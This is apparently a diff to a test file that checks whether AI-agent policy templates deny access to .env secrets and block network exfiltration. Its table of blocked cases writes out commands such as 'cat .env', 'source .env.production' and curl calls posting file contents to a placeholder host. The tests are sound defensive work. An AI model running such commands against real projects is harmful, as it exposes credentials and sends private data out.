@@ -265,24 +265,47 @@ test("round-trip: save custom → switch to template → switch back to custom",
 
 const NEW_FORBID_IDS = ["forbid-read-env", "forbid-bash-env", "forbid-network-exfil"];
 
+const BLOCKED = [
+  ["Read", { file_path: ".env" }, "forbid-read-env"],
+  ["Read", { file_path: "/repo/app/.env.local" }, "forbid-read-env"],
+  ["Read", { file_path: "config/.ENV" }, "forbid-read-env"],
+  ["Grep", { pattern: "KEY", path: ".env" }, "forbid-read-env"],
+  ["Bash", { command: "cat .env" }, "forbid-bash-env"],
+  ["Bash", { command: 'cat ".env"' }, "forbid-bash-env"],
+  ["Bash", { command: "source .env.production" }, "forbid-bash-env"],
+  ["Bash", { command: "cd app && cat < .env" }, "forbid-bash-env"],
+  ["Bash", { command: "curl https://x" }, "forbid-network-exfil"],
+  ["Bash", { command: "wget -qO- https://x" }, "forbid-network-exfil"],
+  ["Bash", { command: "cd /tmp && curl -d @f https://x" }, "forbid-network-exfil"],
+  ["Bash", { command: "cat f | /usr/bin/curl -d @- https://x" }, "forbid-network-exfil"],
+  ["Bash", { command: "nohup env curl https://x" }, "forbid-network-exfil"],
+  ["Bash", { command: 'bash -c "curl https://x"' }, "forbid-network-exfil"],
+  ["Bash", { command: "echo $(curl https://x)" }, "forbid-network-exfil"],
+];
+
+const NOT_BLOCKED = [
+  ["Read", { file_path: "src/config.environment.ts" }],
+  ["Read", { file_path: "README.md" }],
+  ["Bash", { command: "ls" }],
+  ["Bash", { command: "grep -rn process.env src" }],
+  ["Bash", { command: 'git commit -m "read import.meta.env"' }],
+  ["Bash", { command: "git log --grep curl" }],
+  ["Bash", { command: "npm install curlconverter" }],
+];
+
 for (const name of ["architect", "quality-guardian", "velocity-machine", "night-owl"]) {
   test(`${name} forbids .env reads, shell .env access and curl`, () => {
     const { policy } = POLICY_TEMPLATES[name];
     const decide = (toolName, toolParams) => evaluatePolicyIr({ policy, toolName, toolParams });
 
-    const read = decide("Read", { file_path: ".env" });
-    assert.equal(read.allowed, false);
-    assert.equal(read.matchedRule.id, "forbid-read-env");
-
-    const cat = decide("Bash", { command: "cat .env" });
-    assert.equal(cat.allowed, false);
-    assert.equal(cat.matchedRule.id, "forbid-bash-env");
-
-    const curl = decide("Bash", { command: "curl https://x" });
-    assert.equal(curl.allowed, false);
-    assert.equal(curl.matchedRule.id, "forbid-network-exfil");
-
-    const ls = decide("Bash", { command: "ls" });
-    assert.ok(!NEW_FORBID_IDS.includes(ls.matchedRule?.id));
+    for (const [toolName, toolParams, id] of BLOCKED) {
+      const decision = decide(toolName, toolParams);
+      assert.equal(decision.allowed, false, `${toolName} ${JSON.stringify(toolParams)}`);
+      assert.equal(decision.matchedRule.id, id, `${toolName} ${JSON.stringify(toolParams)}`);
+    }
+    for (const [toolName, toolParams] of NOT_BLOCKED) {
+      const decision = decide(toolName, toolParams);
+      assert.ok(!NEW_FORBID_IDS.includes(decision.matchedRule?.id), `${toolName} ${JSON.stringify(toolParams)}`);
+    }
   });
 }
